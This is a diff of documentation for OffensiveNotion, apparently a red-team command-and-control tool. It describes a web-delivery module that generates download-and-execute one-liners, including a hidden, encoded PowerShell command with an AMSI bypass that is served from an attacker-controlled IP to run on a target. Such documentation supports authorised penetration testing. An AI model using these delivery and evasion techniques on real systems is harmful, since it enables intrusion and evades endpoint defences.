@@ -1,7 +1,7 @@
 Other information about OffensiveNotion that you may find useful.
 
 ## Web Delivery
-Inspired by Metasploit Framework's `web_delivery` module, OffensiveNotion has a lightweight web delivery module of its own. You can start it by using the `main.py` script when building your agent. Once the agent has finished compiling, it is served out using a simple Flask server and provides a convinient one-liner for download and execution on the target based on your provided parameters.
+Inspired by Metasploit Framework's `web_delivery` module, OffensiveNotion has a lightweight web delivery module of its own. You can start it by using the `main.py` script when building your agent. Once the agent has finished compiling, it is served out using a simple Flask server and provides a convenient one-liner for download and execution on the target based on your provided parameters.
 
 ### Usage
 Web delivery uses the following parameters which can be seen in the help message for `main.py`:
@@ -19,14 +19,14 @@ Web delivery uses the following parameters which can be seen in the help message
   -p PORT, --port PORT  Web server host port.
 ```
 ### Methods for Delivery
-* `powershell`: Creates a base64 encoded PowerShell one-liner that includes an AMSI bypass.
+* `powershell`: Creates a base64 encoded PowerShell one-liner that includes an AMSI bypass. Also prompts to input a custom AMSI bypass if you have one on hand.
 * `wget-linux`: Creates a simple bash one-liner to download and execute the agent via `wget`.
 * `wget-psh`: Creates a one-liner that uses the PowerShell `wget` cmdlet, which is a short-hand version of Invoke-WebRequest. This method does not include an AMSI bypass. 
 * `python-linux`: Creates a python3 one-liner to download and exec() the agent.
 * `python-windows`: Creates a python3 one-liner to download and exec() the agent.
 
 ### Examples
-Use the `powershell` method to host and serve a Windows agent on port 8080:
+Use the `powershell` method to host and serve a Windows agent on port 8080. Note that it prompts you to input your favorite AMSI bypass:
 ```
 husky@ubuntu:~/Desktop/OffensiveNotion$ sudo python3 main.py -o windows -b release -w -m powershell -ip 10.10.1.130 -p 8080
 [*] Checking Docker...
@@ -34,6 +34,8 @@ husky@ubuntu:~/Desktop/OffensiveNotion$ sudo python3 main.py -o windows -b relea
 ...[snip]...
 [*] Copying agent
 [*] Generating payload
+[!] Enter your favorite AMSI bypass. Leave blank for a default > [...enter or leave blank]
+
 [!] Run this on the target host:
 [*] powershell.exe -nop -w hidden -ep bypass -e JABRAGYAbAB0AEcATQBmAGkAPQAkAG4AdQBsAGwAOwAkAGcAdAB......
 
